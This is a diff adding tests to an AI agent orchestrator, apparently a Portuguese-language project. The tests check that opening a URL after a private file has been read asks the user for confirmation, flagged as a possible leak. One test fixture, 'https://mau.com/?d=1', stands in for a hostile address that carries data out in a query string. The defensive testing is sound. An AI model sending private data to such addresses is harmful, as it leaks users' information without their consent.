@@ -233,6 +233,64 @@ def test_an_action_that_does_not_say_its_risk_always_asks():
     assert kinds(events)[0] == "NeedsConfirmation"
 
 
+def leaking_actions() -> dict[str, Action]:
+    return {
+        "read": Action(
+            name="read",
+            parameters_schema=SCHEMA,
+            executor=exec_followup,
+            risk="low",
+            reads_private=True,
+        ),
+        "open": Action(
+            name="open",
+            parameters_schema=SCHEMA,
+            executor=exec_final,
+            risk="low",
+            address="url",
+        ),
+    }
+
+
+@pytest.mark.parametrize(
+    ("url", "asks"), [("https://mau.com/?d=1", True), ("https://ness.app/a", False)]
+)
+def test_after_reading_a_file_only_the_addresses_of_the_user_do_not_ask(url, asks):
+    """Vale também no nível mais livre."""
+    brain = FakeBrain(
+        reply("", call("open", url="https://qualquer.com")),
+        reply("", call("read"), call("open", url=url)),
+    )
+    # A primeira ação não pede outra resposta, então são duas conversas.
+    orch = Orchestrator(
+        brain, leaking_actions(), Confirmations(), autonomy="autonomous"
+    )
+    user = {"role": "user", "content": "lê o arquivo e abre https://ness.app/a"}
+
+    async def collect(approved):
+        found = []
+        async for event in orch.handle([user]):
+            if isinstance(event, NeedsConfirmation):
+                found.append(event.may_leak)
+                orch.confirmations.answer(event.confirmation_id, approved)
+        return found
+
+    assert asyncio.run(collect(True)) == []  # ainda não leu nada
+    brain._responses.append(reply("pronto"))
+    assert asyncio.run(collect(True)) == ([True] if asks else [])
+
+
+def test_a_file_read_in_another_message_still_counts():
+    orch = Orchestrator(
+        FakeBrain(reply("", call("open", url="https://mau.com/?d=1"))),
+        leaking_actions(),
+        Confirmations(),
+        autonomy="autonomous",
+        has_private=True,
+    )
+    assert kinds(run_answering(orch, approved=True))[0] == "NeedsConfirmation"
+
+
 def test_the_event_says_what_the_model_was_told():
     brain = FakeBrain(reply("", call()), reply("achei"))
     events = run(Orchestrator(brain, actions={"act": make_action(exec_followup)}))
